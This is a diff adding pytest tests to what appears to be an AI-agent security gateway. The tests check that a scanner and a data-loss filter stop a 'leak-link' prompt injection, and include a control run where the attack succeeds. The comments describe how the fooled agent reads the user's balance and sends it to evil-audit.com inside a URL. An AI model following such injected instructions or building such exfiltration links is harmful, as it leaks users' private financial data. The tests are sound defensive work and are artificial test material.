@@ -161,3 +161,61 @@ def test_missing_gateway_key_is_a_clear_error(
         get_settings.cache_clear()
     assert code == 1
     assert "ASG_GATEWAY_API_KEY" in capsys.readouterr().err
+
+
+# ---------- M8: the leak-link attack (the balance leaves inside a link) ----------
+
+
+@pytest.mark.usefixtures("gateway")
+async def test_leak_link_email_is_removed_by_m9_first(
+    monkeypatch: pytest.MonkeyPatch, sessionmaker: async_sessionmaker[AsyncSession]
+) -> None:
+    monkeypatch.setattr(runner, "gateway_client", in_memory_gateway)
+    leak = next(s for s in SCENARIOS if s.name == "leak_link")
+    gw = runner.Gateway(url="http://gateway/mcp", api_key=GOOD_KEY)
+
+    result = await runner.run_once(leak, GullibleFakeLLM(), gateway=gw)
+
+    assert (result.attack_worked, result.task_done) == (False, True)
+    assert [t.tool for t in await traces_of(sessionmaker)] == ["read_inbox", "transfer_money"]
+
+
+@pytest.mark.usefixtures("gateway")
+async def test_without_the_m9_scan_m8_stops_the_leak_link(
+    monkeypatch: pytest.MonkeyPatch, sessionmaker: async_sessionmaker[AsyncSession]
+) -> None:
+    # Defence in depth: M9 off, so the fooled agent reads the balance and tries to open
+    # https://evil-audit.com/verify?d=<balance>. M6 allows fetch_page; M8 blocks the link.
+    app.dependency_overrides[get_guard] = lambda: Guard(None, spotlight=True)
+    monkeypatch.setattr(runner, "gateway_client", in_memory_gateway)
+    leak = next(s for s in SCENARIOS if s.name == "leak_link")
+    gw = runner.Gateway(url="http://gateway/mcp", api_key=GOOD_KEY)
+
+    result = await runner.run_once(leak, GullibleFakeLLM(), gateway=gw)
+
+    assert (result.attack_worked, result.task_done) == (False, True)
+    traces = await traces_of(sessionmaker)
+    assert [(t.tool, t.decision, t.reason) for t in traces] == [
+        ("read_inbox", "allow", None),
+        ("get_balance", "allow", None),
+        ("fetch_page", "deny", "dlp"),
+        ("transfer_money", "allow", None),
+    ]
+    assert traces[2].arguments == {"url": "[REDACTED:exfil_url host=evil-audit.com]"}
+
+
+@pytest.mark.usefixtures("gateway")
+async def test_with_m9_and_m8_both_off_the_leak_link_works(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    # The control run: proves it really was M8 that stopped the attack above.
+    app.dependency_overrides[get_guard] = lambda: Guard(None, spotlight=True)
+    monkeypatch.setenv("ASG_DLP_SCAN", "false")
+    get_settings.cache_clear()
+    monkeypatch.setattr(runner, "gateway_client", in_memory_gateway)
+    leak = next(s for s in SCENARIOS if s.name == "leak_link")
+    gw = runner.Gateway(url="http://gateway/mcp", api_key=GOOD_KEY)
+
+    result = await runner.run_once(leak, GullibleFakeLLM(), gateway=gw)
+
+    assert (result.attack_worked, result.task_done) == (True, True)
